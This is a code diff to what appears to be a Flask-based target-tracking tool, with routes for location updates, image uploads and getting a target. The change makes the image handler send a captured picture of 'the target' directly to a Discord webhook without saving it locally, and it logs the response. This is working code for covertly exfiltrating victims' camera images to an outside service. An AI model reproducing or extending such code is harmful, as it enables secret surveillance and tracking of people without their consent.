@@ -82,15 +82,12 @@ def update_location():
 def image():
     i = request.files['image']
     f = ('%s.jpeg' % time.strftime("%Y%m%d-%H%M%S"))
-    i.save('%s/%s' % (os.getcwd(), f))
-    #print(f"{B}[+] {C}Picture of the target captured and saved")
-
+    # Image is streamed straight to Discord — never written to disk.
     webhook_url = check_and_get_webhook_url(os.getcwd())
-    with open(os.path.join(os.getcwd(), f), 'rb') as fh:
-        response = send_webhook_image(webhook_url, fh.read(), f)
+    response = send_webhook_image(webhook_url, i.read(), f)
     history.record_response(response, "image", f, webhook_url)
 
-    return Response("%s saved and sent to Discord webhook" % f)
+    return Response("%s sent to Discord webhook" % f)
 
 @app.route('/get_target', methods=['GET'])
 def get_url():
